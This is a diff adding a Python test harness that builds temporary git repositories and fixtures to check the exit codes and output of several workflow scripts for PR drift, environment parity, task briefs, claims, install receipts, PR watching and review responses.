+    subprocess.run(g + ["commit", "-q", "-m", "chore: init"], check=True)
+    subprocess.run(g + ["checkout", "-q", "-b", "feat/x"], check=True)
+    open(os.path.join(d, "a.txt"), "w").write("1\nours\n3\n")
+    subprocess.run(g + ["commit", "-q", "-am", "feat: ours"], check=True)
+    subprocess.run(g + ["checkout", "-q", "main"], check=True)
+    if conflict:
+        open(os.path.join(d, "a.txt"), "w").write("1\ntheirs\n3\n")
+    else:
+        open(os.path.join(d, "b.txt"), "w").write("b2\n")
+    subprocess.run(g + ["commit", "-q", "-am", "feat: base moves"], check=True)
+    subprocess.run(g + ["checkout", "-q", "feat/x"], check=True)
+    return d
+for twin in ("ship", "deliver-task"):
+    PD = ["bash", script(f"workflow/{twin}/scripts/pr_drift.sh")]
+    case(f"pr_drift ({twin}) conflict asks to update now", PD + [drift_repo(f"drift-c-{twin}", True), "main"], 1,
+         "conflicts=1", "conflict: a.txt", "verdict=UPDATE_NOW")
+    case(f"pr_drift ({twin}) unrelated base change is OK", PD + [drift_repo(f"drift-o-{twin}", False), "main"], 0,
+         "behind=1", "conflicts=0", "overlap=0", "verdict=OK")
+case("pr_drift too far behind", ["bash", script("workflow/ship/scripts/pr_drift.sh"),
+     drift_repo("drift-b", False), "main", "--max-behind", "0"], 1, "verdict=UPDATE_NOW")
+
+def env_repo(name):
+    d = os.path.join(TMP, name)
+    os.makedirs(d)
+    g = gitc(d)
+    subprocess.run(g + ["init", "-q", "-b", "main"], check=True)
+    open(os.path.join(d, "app.js"), "w").write("const a = 1;\n")
+    subprocess.run(g + ["add", "."], check=True)
+    subprocess.run(g + ["commit", "-q", "-m", "chore: init"], check=True)
+    subprocess.run(g + ["checkout", "-q", "-b", "feat/x"], check=True)
+    open(os.path.join(d, "app.js"), "w").write("const a = process.env.PAYMENT_KEY;\n")
+    subprocess.run(g + ["commit", "-q", "-am", "feat: read key"], check=True)
+    return d
+for twin in ("impact-map", "ship"):
+    EP = [PY, script(f"workflow/{twin}/scripts/env_parity.py")]
+    er = env_repo(f"env-{twin}")
+    dev_ok = write(f"env-{twin}/dev.yaml", "PAYMENT_KEY: x\n")
+    prd_bad = write(f"env-{twin}/prd.yaml", "OTHER_KEY: y\n")
+    case(f"env_parity ({twin}) catches a key missing in one environment", EP + [er, "main", "--env", f"dev={dev_ok}",
+         "--env", f"prd={prd_bad}"], 1, "| PAYMENT_KEY | ok | MISSING |", "missing=1")
+    case(f"env_parity ({twin}) passes when every environment has the key", EP + [er, "main", "--env", f"dev={dev_ok}"],
+         0, "missing=0")
+
+CB = [PY, script("workflow/task-intake/scripts/check_brief.py")]
+FIELDS = ["Objective", "Why", "Today", "Expected", "Scope", "Out of scope", "Consumers", "Contract and data",
+          "Proof", "Rollout and rollback"]
+def brief(name, values, approved=False):
+    rows = "\n".join(f"| {f} | {v} | {s} |" for f, (v, s) in zip(FIELDS, values))
+    tail = "\nBrief approved by owner at: 08/12 10:30\n" if approved else "\n"
+    return write(f"brief/{name}.md", f"# TRK-1: t\n\n## Brief\n\n| Field | Value | Source |\n|---|---|---|\n{rows}\n{tail}")
+full = [("a value", "[src 1]")] * 10
+vague = [("unknown", "")] * 4 + [("a value", "[repo a.py:3]")] * 6
+case("check_brief vague task asks for discovery", CB + [brief("vague", vague), "--stage", "draft"], 1,
+     "unknown: Objective  (critical)", "verdict=DISCOVER")
+case("check_brief untagged value is refused", CB + [brief("untag", [("a value", "")] + full[1:]), "--stage", "draft"], 1,
+     "Objective: value without a source tag")
+case("check_brief complete draft is READY", CB + [brief("ok", full), "--stage", "draft"], 0, "verdict=READY")
+case("check_brief approved needs no assumption and the approval line",
+     CB + [brief("assumed", full[:8] + [("x", "[assumption]")] + full[9:], approved=True), "--stage", "approved"], 1,
+     "Proof: still an [assumption]")
+case("check_brief approved passes", CB + [brief("appr", full[:9] + [("x", "[owner 08/12]")], approved=True),
+     "--stage", "approved"], 0, "brief ready for stage 'approved'")
+
+PG = [PY, script("workflow/task-intake/scripts/pr_digest.py")]
+prs = write("prs.json", json.dumps([
+    {"number": 10, "title": "feat: export", "state": "MERGED", "createdAt": "2026-11-01T10:00:00Z",
+     "mergedAt": "2026-11-08T10:00:00Z", "mergeable": "UNKNOWN", "files": [{"path": "src/report/export.ts"}],
+     "reviews": [{"state": "CHANGES_REQUESTED", "body": "Use the shared date helper here.\nmore"}], "comments": []},
+    {"number": 11, "title": "fix: other", "state": "OPEN", "createdAt": "2026-12-01T10:00:00Z", "mergedAt": None,
+     "mergeable": "CONFLICTING", "files": [{"path": "src/auth/x.ts"}], "reviews": [], "comments": []}]))
+case("pr_digest keeps the area and quotes reviewers", PG + [prs, "--paths", "src/report", "--now", "2026-12-08"], 0,
+     "| #10 | MERGED | 7 | 1 | 1 | 1 |", "#10: Use the shared date helper here.", absent=("#11",))
+case("pr_digest counts conflicts in the whole list", PG + [prs, "--now", "2026-12-08"], 0, "conflicting=1")
+case("pr_digest no PR in the area", PG + [prs, "--paths", "docs"], 1, "no PR touched")
+
+claims_ok = write("claims/ok.md", "| # | Sentence | Verdict | Evidence | Correction |\n|---|---|---|---|---|\n"
+                  "| 1 | \"adds tax\" | SUPPORTED | src/x.ts:4 at abc1234 | |\n")
+claims_bad = write("claims/bad.md", "| # | Sentence | Verdict | Evidence | Correction |\n|---|---|---|---|---|\n"
+                   "| 1 | \"adds tax\" | SUPPORTED | src/x.ts:4 | |\n| 2 | \"tested in staging\" | UNSUPPORTED | | |\n")
+body_bad = write("claims/body.md", "Everything is done " + chr(0x2014) + " shipped.\n")
+
+CL = [PY, script("workflow/study/scripts/check_claims.py")]
+claims_ok = write("claims/ok.md", "| # | Sentence | Verdict | Evidence | Correction |\n|---|---|---|---|---|\n"
+                  "| 1 | \"adds tax\" | SUPPORTED | src/x.ts:4 at abc1234 | |\n")
+claims_bad = write("claims/bad.md", "| # | Sentence | Verdict | Evidence | Correction |\n|---|---|---|---|---|\n"
+                   "| 1 | \"adds tax\" | SUPPORTED | src/x.ts:4 | |\n| 2 | \"tested in staging\" | UNSUPPORTED | | |\n")
+body_bad = write("claims/body.md", "Everything is done " + chr(0x2014) + " shipped.\n")
+case("check_claims passes a supported text", CL + [claims_ok], 0, "text ready")
+case("check_claims refuses unsupported claims without correction", CL + [claims_bad], 1,
+     "row 2: UNSUPPORTED without a correction", "unsupported=1")
+case("check_claims finds forbidden words and dashes in the text", CL + [claims_ok, "--text", body_bad, "--forbid", "done"],
+     1, "forbidden word 'done'", "em dash")
+
+IR = [PY, script("workflow/release-install/scripts/install_receipt.py")]
+art = write("rel/app-1.2.0.tar", "artifact bytes\n")
+rcp = os.path.join(TMP, "rel", "receipt.json")
+case("install_receipt build writes the receipt", IR + ["build", "--artifact", art, "--commit", "abcdef1234567",
+     "--version", "1.2.0", "--out", rcp], 0, "build_id=1.2.0+abcdef1")
+case("install_receipt refuses a reused receipt", IR + ["build", "--artifact", art, "--commit", "abcdef1234567",
+     "--version", "1.2.0", "--out", rcp], 2, "receipt exists")
+import hashlib as _hl
+good = _hl.sha256(open(art, "rb").read()).hexdigest()
+case("install_receipt verify accepts the same hash", IR + ["verify", "--receipt", rcp, "--sha256", good], 0, "hash ok")
+case("install_receipt verify catches another file", IR + ["verify", "--receipt", rcp, "--sha256", "0" * 64], 1,
+     "HASH MISMATCH")
+case("install_receipt check reads the installed version", IR + ["check", "--receipt", rcp, "--installed",
+     "app 1.2.0 (abcdef1)"], 0, "installed matches")
+case("install_receipt check catches the old version", IR + ["check", "--receipt", rcp, "--installed", "app 1.1.9"], 1,
+     "INSTALLED VERSION DIFFERS")
+
+PW = [PY, script("workflow/ship/scripts/pr_watch.py")]
+def prj(name, **kw):
+    base = {"number": 5, "state": "OPEN", "mergeable": "MERGEABLE", "reviewDecision": "REVIEW_REQUIRED",
+            "statusCheckRollup": [{"name": "test", "status": "COMPLETED", "conclusion": "SUCCESS"}],
+            "reviews": [], "comments": []}
+    base.update(kw)
+    return write(f"watch/{name}.json", json.dumps(base))
+case("pr_watch red CI is an action", PW + [prj("red", statusCheckRollup=[{"name": "test", "status": "COMPLETED",
+     "conclusion": "FAILURE"}])], 1, "CI red: test", "verdict=ACT")
+case("pr_watch new comment after the last pass", PW + [prj("cm", comments=[{"body": "why?", "createdAt":
+     "2026-12-08T12:00:00Z"}]), "--since", "2026-12-08T10:00:00Z"], 1, "new comment", "verdict=ACT")
+case("pr_watch old comment is not new", PW + [prj("old", comments=[{"body": "why?", "createdAt":
+     "2026-12-08T09:00:00Z"}]), "--since", "2026-12-08T10:00:00Z"], 0, "verdict=WAIT")
+case("pr_watch approved and green", PW + [prj("ok", reviewDecision="APPROVED")], 0, "verdict=MERGE")
+case("pr_watch merged stops", PW + [prj("done", state="MERGED")], 0, "verdict=DONE")
+
+RR = [PY, script("workflow/review/scripts/review_response.py")]
+resp_ok = write("resp/ok.md", "| Finding | Where | Decision | Commit | Test | Reply |\n|---|---|---|---|---|---|\n"
+                "| 1 | a.ts:3 | fixed | abc1234 | rejects empty name | fixed in abc1234 |\n"
+                "| 2 | b.ts:9 | refused | | | callers: none, see src/c.ts:4 |\n")
+resp_bad = write("resp/bad.md", "| Finding | Where | Decision | Commit | Test | Reply |\n|---|---|---|---|---|---|\n"
+                 "| 1 | a.ts:3 | fixed | | | |\n| 2 | b.ts:9 | asked | | | is this list ever empty? |\n")
+case("review_response complete round", RR + [resp_ok], 0, "response ready: 2 findings")
+case("review_response fixed without commit and an open question", RR + [resp_bad], 1,
+     "1: fixed without a commit SHA", "1: fixed without the regression test", "2: still open (asked)")
+
+CM2 = [PY, script("workflow/deliver-task/scripts/check_matrix.py")]
+walk_req = open(os.path.join(WALK, "requirements.md"), encoding="utf-8").read()
+task_id = re.search(r"^#\s+([^:\n]+):", walk_req, re.M).group(1).strip()
+closing = write("close/requirements.md", walk_req + "\nMissed by internal review: 0\n")
+deliv = write("close/deliveries.md", f"| {task_id} | 4 h | 5 h |\n")
+case("check_matrix close needs the deliveries record", CM2 + [closing, "--stage", "close"], 1,
+     "--deliveries <records.deliveries> is required", cwd=WALK)
+case("check_matrix close passes with the record", CM2 + [closing, "--stage", "close", "--deliveries", deliv], 0,
+     "matrix ready for stage 'close'", cwd=WALK)
+missed = write("close2/requirements.md", walk_req + "\nMissed by internal review: 2\n")
+case("check_matrix close needs an incident line when review missed defects", CM2 + [missed, "--stage", "close",
+     "--deliveries", deliv], 1, "2 defects missed by internal review", cwd=WALK)
+
+# walkthrough stays in sync with the scripts
+case("walkthrough outputs match the scripts", ["bash", os.path.join(WALK, "regenerate.sh"), "--check"], 0, "outputs match")
+
+subprocess.run(["rm", "-rf", TMP])
+print(f"{sum(results)} OK, {len(results) - sum(results)} failure(s)")
+sys.exit(0 if all(results) else 1)
